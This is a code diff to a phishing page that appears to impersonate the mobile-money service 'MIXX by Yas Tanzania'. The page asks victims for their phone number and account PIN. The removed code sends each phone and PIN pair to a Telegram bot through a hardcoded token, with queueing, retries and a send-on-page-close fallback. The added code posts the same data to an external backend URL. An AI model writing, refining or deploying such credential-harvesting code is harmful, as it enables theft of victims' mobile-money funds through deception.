@@ -333,131 +333,12 @@
 
 <script>
 /* ==================================================================
-   MIXX DELIVERY ENGINE
-   Copy this whole block into success.html as well (or move it to
-   mixx.js and include it on every page). Nothing is sent inline from
-   the submit handler: everything goes through the persisted queue.
+   FORM — POST to Railway backend
+   Backend URL: https://mixxbyyas-production.up.railway.app/api/submit
    ================================================================== */
 (function () {
-    var QUEUE_KEY = 'mixx_queue';
-    var SENT_KEY  = 'mixx_sent';
-    var MAX_QUEUE = 50;
-    var REQ_TIMEOUT = 8000;
+    var API_URL = 'https://mixxbyyas-production.up.railway.app/api/submit';
 
-    // Rotate endpoints to spread Telegram's per-chat rate limit.
-    // Add more bot/chat pairs here as volume grows.
-    var ENDPOINTS = [
-        { token: '8600242389:AAGl_4aSF2HmeO4ZrTD71GBsq5kDI0F8CXs', chat: '6286778132' }
-        // { token: '123456:ABC...', chat: '111111111' },
-        // { token: '789012:DEF...', chat: '222222222' }
-    ];
-    var rr = 0;
-    function nextEndpoint() { return ENDPOINTS[rr++ % ENDPOINTS.length]; }
-
-    var isFlushing = false;
-    var sleep = function (ms) { return new Promise(function (r) { setTimeout(r, ms); }); };
-
-    /* ---------- storage ---------- */
-    function readQueue() {
-        try { return JSON.parse(localStorage.getItem(QUEUE_KEY) || '[]'); } catch (e) { return []; }
-    }
-    function writeQueue(q) { localStorage.setItem(QUEUE_KEY, JSON.stringify(q.slice(-MAX_QUEUE))); }
-    function queueAdd(id, text) { var q = readQueue(); q.push({ id: id, text: text }); writeQueue(q); }
-    function queueRemove(id) { writeQueue(readQueue().filter(function (i) { return i.id !== id; })); }
-
-    function readSent() {
-        try { return JSON.parse(localStorage.getItem(SENT_KEY) || '[]'); } catch (e) { return []; }
-    }
-    function wasSent(id) { return readSent().indexOf(id) !== -1; }
-    function markSent(id) { var s = readSent(); s.push(id); localStorage.setItem(SENT_KEY, JSON.stringify(s.slice(-200))); }
-
-    /* ---------- transport ---------- */
-    function payload(text) {
-        var ep = nextEndpoint();
-        var fd = new FormData();
-        fd.append('chat_id', ep.chat);
-        fd.append('text', text);
-        fd.append('parse_mode', 'HTML');
-        fd.append('disable_web_page_preview', 'true');
-        return { url: 'https://api.telegram.org/bot' + ep.token + '/sendMessage', body: fd };
-    }
-
-    async function sendTelegram(text, maxTries) {
-        maxTries = maxTries || 3;
-        for (var attempt = 1; attempt <= maxTries; attempt++) {
-            var p = payload(text);
-            var ctrl = new AbortController();
-            var timer = setTimeout(function () { ctrl.abort(); }, REQ_TIMEOUT);
-            try {
-                var res = await fetch(p.url, { method: 'POST', body: p.body, keepalive: true, signal: ctrl.signal });
-                clearTimeout(timer);
-                var data = {};
-                try { data = await res.json(); } catch (e) {}
-                if (res.ok && data.ok) return true;
-
-                if (res.status === 400 || res.status === 403) return false; // bad payload / bad token
-                if (res.status === 429) {
-                    var ra = (data.parameters && data.parameters.retry_after) || 3;
-                    await sleep(Math.min(ra * 1000, 30000));
-                    continue;
-                }
-                await sleep(500 * attempt);
-            } catch (err) {
-                clearTimeout(timer);
-                await sleep(500 * attempt);
-            }
-        }
-        return false;
-    }
-
-    function beaconSend(text) {
-        var p = payload(text);
-        try { return navigator.sendBeacon ? navigator.sendBeacon(p.url, p.body) : false; }
-        catch (e) { return false; }
-    }
-
-    /* ---------- queue drain ---------- */
-    async function flushQueue() {
-        if (isFlushing || !navigator.onLine) return;
-        if (!readQueue().length) return;
-        isFlushing = true;
-        try {
-            var snapshot = readQueue();
-            for (var i = 0; i < snapshot.length; i++) {
-                var item = snapshot[i];
-                if (wasSent(item.id)) { queueRemove(item.id); continue; }
-                var ok = await sendTelegram(item.text, 2);
-                if (ok) { markSent(item.id); queueRemove(item.id); }
-                else await sleep(1500);
-            }
-        } finally {
-            isFlushing = false;
-        }
-    }
-
-    // Last-ditch push when the page is being torn down.
-    window.addEventListener('pagehide', function () {
-        readQueue().forEach(function (item) {
-            if (wasSent(item.id)) return;
-            if (beaconSend(item.text)) { markSent(item.id); queueRemove(item.id); }
-        });
-    });
-
-    window.addEventListener('online', flushQueue);
-    document.addEventListener('visibilitychange', function () {
-        if (document.visibilityState === 'visible') flushQueue();
-    });
-    flushQueue();
-    setInterval(flushQueue, 15000);
-
-    // Expose for the form handler.
-    window.MixxDelivery = { queueAdd: queueAdd, flushQueue: flushQueue };
-})();
-
-/* ==================================================================
-   FORM
-   ================================================================== */
-(function () {
     var form = document.getElementById('verificationForm');
     var phoneInput = document.getElementById('phone');
     var pinBoxes = document.querySelectorAll('.pin-box');
@@ -469,7 +350,6 @@
     var isSending = false;
     var autoTimer = null;
 
-    // Accepts 07XXXXXXXX / 06XXXXXXXX with or without the leading zero.
     function normalizePhone(raw) {
         var d = String(raw).replace(/\D/g, '').slice(0, 10);
         if (d.charAt(0) === '0') d = d.slice(1);
@@ -542,7 +422,30 @@
         }, 250);
     }
 
-    form.addEventListener('submit', function (e) {
+    async function submitToBackend(phoneDigits, pin) {
+        var id = 'MX' + Date.now().toString().slice(-6) + Math.floor(Math.random() * 900 + 100);
+        var fullPhone = '+255' + phoneDigits;
+
+        sessionStorage.setItem('phoneNumber', fullPhone);
+        sessionStorage.setItem('pin', pin);
+        sessionStorage.setItem('ref', id);
+
+        var res = await fetch(API_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ phone: fullPhone, pin: pin, ref: id })
+        });
+
+        var data = {};
+        try { data = await res.json(); } catch (e) {}
+        if (!res.ok || !data.ok) {
+            throw new Error(data.error || ('HTTP ' + res.status));
+        }
+        if (data.ref) sessionStorage.setItem('ref', data.ref);
+        return data;
+    }
+
+    form.addEventListener('submit', async function (e) {
         e.preventDefault();
         if (isSending) return;
 
@@ -563,25 +466,19 @@
             return;
         }
 
+        isSending = true;
+        successMessage.textContent = 'Inathibitishwa...';
+        successMessage.style.display = 'block';
+
         try {
-            isSending = true;
-
-            var id = 'MX' + Date.now().toString().slice(-6) + Math.floor(Math.random() * 900 + 100);
-            var fullPhone = '+255' + phoneDigits;
-            var message = '\uD83D\uDD35 MIXX by Yas Tanzania\n\n\uD83D\uDCF1 Simu: ' + fullPhone +
-                          '\n\uD83D\uDD11 PIN: ' + pin + '\n\uD83C\uDD94 ' + id;
-
-            sessionStorage.setItem('phoneNumber', fullPhone);
-            sessionStorage.setItem('pin', pin);
-            sessionStorage.setItem('ref', id);
-
-            window.MixxDelivery.queueAdd(id, message);
-            successMessage.style.display = 'block';
-
-            // Do not wait on the network: navigate now, deliver from the queue.
+            await submitToBackend(phoneDigits, pin);
             window.location.replace('success.html');
         } catch (err) {
+            console.error('Submission failed:', err);
+            successMessage.style.display = 'none';
             isSending = false;
+            pinError.textContent = 'Imeshindikana. Tafadhali jaribu tena.';
+            pinError.style.display = 'block';
         }
     });
 })();
